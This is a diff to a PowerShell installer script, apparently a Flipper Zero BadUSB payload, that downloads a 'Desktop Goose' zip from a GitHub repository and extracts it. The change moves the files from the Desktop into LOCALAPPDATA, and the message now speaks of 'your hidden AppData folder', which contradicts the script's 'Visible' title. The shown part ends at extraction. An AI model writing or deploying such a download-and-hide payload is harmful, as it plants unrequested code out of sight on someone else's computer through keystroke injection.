@@ -1,13 +1,12 @@
 # Visible Desktop Goose installer/launcher
 $ErrorActionPreference = 'Stop'
 $repoZip = Join-Path $env:TEMP 'DesktopGoose-repository.zip'
-$desktop = [Environment]::GetFolderPath('Desktop')
-$destination = Join-Path $desktop 'DesktopGoose'
+$destination = Join-Path $env:LOCALAPPDATA 'DesktopGoose'
 $repoUrl = 'https://github.com/beatbrothers34-ux/flipper-zero-unzipped-honk-badusb-/archive/refs/heads/main.zip'
 
 Write-Host 'Downloading Desktop Goose from GitHub...'
 Invoke-WebRequest -Uri $repoUrl -OutFile $repoZip
-Write-Host 'Extracting files to your Desktop...'
+Write-Host 'Extracting files into your hidden AppData folder...'
 New-Item -ItemType Directory -Path $destination -Force | Out-Null
 Expand-Archive -LiteralPath $repoZip -DestinationPath $destination -Force
 
